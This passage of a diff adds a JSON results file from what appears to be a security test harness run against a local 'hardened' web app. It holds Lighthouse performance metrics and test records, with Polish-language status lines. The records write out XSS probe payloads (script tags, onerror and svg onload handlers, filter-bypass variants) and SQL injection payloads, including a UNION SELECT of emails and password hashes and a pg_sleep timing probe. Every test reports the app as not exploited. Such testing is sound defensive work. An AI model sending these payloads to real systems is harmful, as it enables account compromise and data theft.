+                    32.16,
+                    44.47,
+                    13.45,
+                    16.17,
+                    12.33
+                  ],
+                  "n": 5
+                },
+                "ttfb": {
+                  "median": 4,
+                  "stdev": 0.55,
+                  "raw": [
+                    4,
+                    5,
+                    5,
+                    4,
+                    4
+                  ],
+                  "n": 5
+                },
+                "si": {
+                  "median": 3070,
+                  "stdev": 19.19,
+                  "raw": [
+                    3050,
+                    3081,
+                    3086,
+                    3042,
+                    3070
+                  ],
+                  "n": 5
+                }
+              }
+            },
+            "/listings": {
+              "lcp": 2601.34,
+              "inp": null,
+              "cls": 0.0,
+              "fcp": 1515.87,
+              "tbt": 25.63,
+              "ttfb": 5,
+              "si": 2501,
+              "performance_score": 96.0,
+              "valid_runs": 5,
+              "_raw": {
+                "lcp": {
+                  "median": 2601.34,
+                  "stdev": 8.8,
+                  "raw": [
+                    2589.92,
+                    2597.33,
+                    2601.34,
+                    2606.23,
+                    2613.16
+                  ],
+                  "n": 5
+                },
+                "inp": {
+                  "median": null,
+                  "stdev": null,
+                  "raw": [],
+                  "n": 0
+                },
+                "cls": {
+                  "median": 0.0,
+                  "stdev": 0.0,
+                  "raw": [
+                    0.0,
+                    0.0,
+                    0.0,
+                    0.0,
+                    0.0
+                  ],
+                  "n": 5
+                },
+                "fcp": {
+                  "median": 1515.87,
+                  "stdev": 3.74,
+                  "raw": [
+                    1510.76,
+                    1515.87,
+                    1521.08,
+                    1514.13,
+                    1515.94
+                  ],
+                  "n": 5
+                },
+                "tbt": {
+                  "median": 25.63,
+                  "stdev": 8.8,
+                  "raw": [
+                    14.96,
+                    11.61,
+                    32.18,
+                    25.63,
+                    28.03
+                  ],
+                  "n": 5
+                },
+                "ttfb": {
+                  "median": 5,
+                  "stdev": 1.92,
+                  "raw": [
+                    5,
+                    6,
+                    4,
+                    9,
+                    5
+                  ],
+                  "n": 5
+                },
+                "si": {
+                  "median": 2501,
+                  "stdev": 16.68,
+                  "raw": [
+                    2501,
+                    2514,
+                    2518,
+                    2477,
+                    2492
+                  ],
+                  "n": 5
+                }
+              }
+            },
+            "/listings/new": {
+              "lcp": 2031.04,
+              "inp": null,
+              "cls": 0.0,
+              "fcp": 2031.04,
+              "tbt": 14.77,
+              "ttfb": 4,
+              "si": 2109,
+              "performance_score": 97.0,
+              "valid_runs": 5,
+              "_raw": {
+                "lcp": {
+                  "median": 2031.04,
+                  "stdev": 44.79,
+                  "raw": [
+                    2031.04,
+                    2024.67,
+                    1942.72,
+                    2058.62,
+                    2040.49
+                  ],
+                  "n": 5
+                },
+                "inp": {
+                  "median": null,
+                  "stdev": null,
+                  "raw": [],
+                  "n": 0
+                },
+                "cls": {
+                  "median": 0.0,
+                  "stdev": 0.0,
+                  "raw": [
+                    0.0,
+                    0.0,
+                    0.0,
+                    0.0,
+                    0.0
+                  ],
+                  "n": 5
+                },
+                "fcp": {
+                  "median": 2031.04,
+                  "stdev": 44.79,
+                  "raw": [
+                    2031.04,
+                    2024.67,
+                    1942.72,
+                    2058.62,
+                    2040.49
+                  ],
+                  "n": 5
+                },
+                "tbt": {
+                  "median": 14.77,
+                  "stdev": 5.59,
+                  "raw": [
+                    13.14,
+                    26.5,
+                    13.59,
+                    14.77,
+                    14.92
+                  ],
+                  "n": 5
+                },
+                "ttfb": {
+                  "median": 4,
+                  "stdev": 2.49,
+                  "raw": [
+                    4,
+                    3,
+                    5,
+                    9,
+                    3
+                  ],
+                  "n": 5
+                },
+                "si": {
+                  "median": 2109,
+                  "stdev": 54.34,
+                  "raw": [
+                    2109,
+                    2105,
+                    1999,
+                    2136,
+                    2120
+                  ],
+                  "n": 5
+                }
+              }
+            }
+          },
+          "lighthouse_version": "13.3.0",
+          "throttling": {
+            "method": "devtools",
+            "rtt_ms": 150,
+            "throughput_kbps": 1638.4,
+            "cpu_slowdown": 4,
+            "form_factor": "mobile"
+          },
+          "protocol": {
+            "n_runs": 5,
+            "warmup_runs": 1,
+            "min_valid_runs": 3,
+            "aggregation": "median"
+          },
+          "chrome_path": "/usr/bin/chromium",
+          "total_valid_pages": 3
+        },
+        "steps_taken": [
+          "\n[/] Warmup run (discarded)...",
+          "  Run 1/5...",
+          "  Run 2/5...",
+          "  Run 3/5...",
+          "  Run 4/5...",
+          "  Run 5/5...",
+          "  Valid runs: 5/5",
+          "/: LCP=3183.21ms  FCP=2039.76ms  TTFB=4ms  TBT=16.17ms  CLS=0.0  Score=91.0",
+          "\n[/listings] Warmup run (discarded)...",
+          "  Run 1/5...",
+          "  Run 2/5...",
+          "  Run 3/5...",
+          "  Run 4/5...",
+          "  Run 5/5...",
+          "  Valid runs: 5/5",
+          "/listings: LCP=2601.34ms  FCP=1515.87ms  TTFB=5ms  TBT=25.63ms  CLS=0.0  Score=96.0",
+          "\n[/listings/new] Warmup run (discarded)...",
+          "  Run 1/5...",
+          "  Run 2/5...",
+          "  Run 3/5...",
+          "  Run 4/5...",
+          "  Run 5/5...",
+          "  Valid runs: 5/5",
+          "/listings/new: LCP=2031.04ms  FCP=2031.04ms  TTFB=4ms  TBT=14.77ms  CLS=0.0  Score=97.0"
+        ],
+        "manual_commands": [],
+        "raw_output": "\n[/] Warmup run (discarded)...\n  Run 1/5...\n  Run 2/5...\n  Run 3/5...\n  Run 4/5...\n  Run 5/5...\n  Valid runs: 5/5\n/: LCP=3183.21ms  FCP=2039.76ms  TTFB=4ms  TBT=16.17ms  CLS=0.0  Score=91.0\n\n[/listings] Warmup run (discarded)...\n  Run 1/5...\n  Run 2/5...\n  Run 3/5...\n  Run 4/5...\n  Run 5/5...\n  Valid runs: 5/5\n/listings: LCP=2601.34ms  FCP=1515.87ms  TTFB=5ms  TBT=25.63ms  CLS=0.0  Score=96.0\n\n[/listings/new] Warmup run (discarded)...\n  Run 1/5...\n  Run 2/5...\n  Run 3/5...\n  Run 4/5...\n  Run 5/5...\n  Valid runs: 5/5\n/listings/new: LCP=2031.04ms  FCP=2031.04ms  TTFB=4ms  TBT=14.77ms  CLS=0.0  Score=97.0",
+        "error": null,
+        "extra": {}
+      },
+      "T01": {
+        "id": "T01",
+        "name": "Stored XSS",
+        "category": "OWASP A05:2025 (Injection)",
+        "stride": [
+          "T",
+          "I"
+        ],
+        "variant": "hardened",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:27:21.664113",
+        "ended_at": "2026-05-27T23:27:22.054850",
+        "duration_seconds": 0.39073824882507324,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {},
+        "steps_taken": [
+          "❌ Login failed"
+        ],
+        "manual_commands": [],
+        "raw_output": "",
+        "error": "Nie udało się zalogować",
+        "extra": {}
+      },
+      "T02": {
+        "id": "T02",
+        "name": "Reflected XSS",
+        "category": "OWASP A05:2025 (Injection)",
+        "stride": [
+          "T"
+        ],
+        "variant": "hardened",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:27:22.055071",
+        "ended_at": "2026-05-27T23:27:22.461052",
+        "duration_seconds": 0.40598297119140625,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {
+          "successful_payloads_count": 0,
+          "total_checks": 60,
+          "successful_payloads": []
+        },
+        "steps_taken": [
+          "\n--- /listings?q= Payload#1: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#6: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#11: \"window.__xss_marker_142857=1\"... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?q= Payload#12: ';window.__xss_marker_142857=1;//... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#1: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#6: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#11: \"window.__xss_marker_142857=1\"... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /listings?category= Payload#12: ';window.__xss_marker_142857=1;//... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#1: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#6: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#11: \"window.__xss_marker_142857=1\"... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /search?q= Payload#12: ';window.__xss_marker_142857=1;//... ---",
+          "  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach",
+          "\n--- /api/listings?q= Payload#1: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#6: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#11: \"window.__xss_marker_142857=1\"... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?q= Payload#12: ';window.__xss_marker_142857=1;//... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#1: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#6: <script>window.__xss_marker_142857=1</script>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#11: \"window.__xss_marker_142857=1\"... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+          "\n--- /api/listings?search= Payload#12: ';window.__xss_marker_142857=1;//... ---",
+          "  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)"
+        ],
+        "manual_commands": [],
+        "raw_output": "\n--- /listings?q= Payload#1: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#6: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#11: \"window.__xss_marker_142857=1\"... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?q= Payload#12: ';window.__xss_marker_142857=1;//... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#1: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#6: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#11: \"window.__xss_marker_142857=1\"... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /listings?category= Payload#12: ';window.__xss_marker_142857=1;//... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#1: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#6: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#11: \"window.__xss_marker_142857=1\"... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /search?q= Payload#12: ';window.__xss_marker_142857=1;//... ---\n  🟢 ODPORNY — marker tylko w bezpiecznych kontekstach\n\n--- /api/listings?q= Payload#1: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#6: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#11: \"window.__xss_marker_142857=1\"... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?q= Payload#12: ';window.__xss_marker_142857=1;//... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#1: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#2: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#3: <svg onload=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#4: <scr<script>ipt>window.__xss_marker_142857=1</scr<... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#5: <math><mtext><table><mglyph><style><img src=x oner... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#6: <script>window.__xss_marker_142857=1</script>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#7: <SCRIPT>window.__xss_marker_142857=1</SCRIPT>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#8: %3Cscript%3Ewindow.__xss_marker_142857=1%3C/script... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#9: <img src=x onerror=window.__xss_marker_142857=1>... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#10: window.__xss_marker_142857=1;alert(1)//... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#11: \"window.__xss_marker_142857=1\"... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)\n\n--- /api/listings?search= Payload#12: ';window.__xss_marker_142857=1;//... ---\n  🟢 ODPORNY (HTTP 500 — app error, payload nie przetwarza się)",
+        "error": null,
+        "extra": {}
+      },
+      "T03": {
+        "id": "T03",
+        "name": "CSRF na Route Handler",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "S",
+          "T"
+        ],
+        "variant": "hardened",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:27:22.461543",
+        "ended_at": "2026-05-27T23:27:22.720488",
+        "duration_seconds": 0.25894641876220703,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {},
+        "steps_taken": [
+          "❌ Login failed"
+        ],
+        "manual_commands": [],
+        "raw_output": "",
+        "error": "Nie udało się zalogować",
+        "extra": {}
+      },
+      "T04": {
+        "id": "T04",
+        "name": "CSRF na Server Action",
+        "category": "OWASP A01:2025 (Broken Access Control)",
+        "stride": [
+          "S",
+          "T"
+        ],
+        "variant": "hardened",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:27:22.720724",
+        "ended_at": "2026-05-27T23:27:23.001980",
+        "duration_seconds": 0.28125786781311035,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {},
+        "steps_taken": [
+          "❌ Login failed"
+        ],
+        "manual_commands": [],
+        "raw_output": "",
+        "error": "Nie udało się zalogować",
+        "extra": {}
+      },
+      "T05": {
+        "id": "T05",
+        "name": "SQL injection",
+        "category": "OWASP A05:2025 (Injection)",
+        "stride": [
+          "T",
+          "I",
+          "E"
+        ],
+        "variant": "hardened",
+        "target_url": "http://app:3000",
+        "started_at": "2026-05-27T23:27:23.002161",
+        "ended_at": "2026-05-27T23:27:23.085351",
+        "duration_seconds": 0.08319497108459473,
+        "exploited": false,
+        "severity": "none",
+        "evidence": {
+          "confirmed_payloads": [],
+          "baseline_response_time": 0.004231452941894531,
+          "sqlmap_available": true
+        },
+        "steps_taken": [
+          "=== Etap 1: szybkie sondy ===",
+          "Baseline: HTTP 500, time=0.00s",
+          "\nPayload: %'--...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %'; SELECT 1--...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %' AND 1=CAST((SELECT 1) AS int)--...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %' OR '1'='1...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %' OR '1'='2...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %' OR pg_sleep(3) IS NULL--...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %' UNION SELECT id,email,password_hash,password_hash,'active...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %' UNION SELECT NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL--...",
+          "  HTTP 500, time=0.00s",
+          "\nPayload: %' UNION SELECT 1,2,3,4,5,6,7,8--...",
+          "  HTTP 500, time=0.00s",
+          "\nsqlmap dostępny: True"
+        ],
+        "manual_commands": [],
